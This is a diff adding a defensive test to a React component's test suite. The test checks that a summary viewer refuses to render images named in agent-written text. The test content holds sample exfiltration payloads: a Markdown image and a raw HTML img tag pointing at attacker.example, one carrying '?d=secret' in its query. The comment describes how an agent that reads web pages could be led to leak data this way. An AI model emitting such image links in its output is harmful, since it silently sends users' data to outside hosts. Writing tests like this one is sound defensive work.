@@ -42,4 +42,26 @@ describe("summary viewer", () => {
       expect(second[key], key).toBe(first[key])
     }
   })
+
+  // The agent writes this text, and reads web pages: a remote image would
+  // fetch, carrying whatever the address holds, without egress consent.
+  it("never loads an image the text names, in Markdown or raw HTML", async () => {
+    render(
+      <SummaryViewer
+        artifact={
+          {
+            ...artifact,
+            content:
+              "Before\n\n![leak](https://attacker.example/x.png?d=secret)\n\n" +
+              '<img src="https://attacker.example/y.png">\n\n' +
+              "![inline](data:image/png;base64,AAAA)\n\nAfter",
+          } as ArtifactDetail
+        }
+      />
+    )
+
+    await screen.findByText("After")
+    expect(document.querySelector("img")).toBeNull()
+    expect(document.body.innerHTML).not.toContain("attacker.example")
+  })
 })
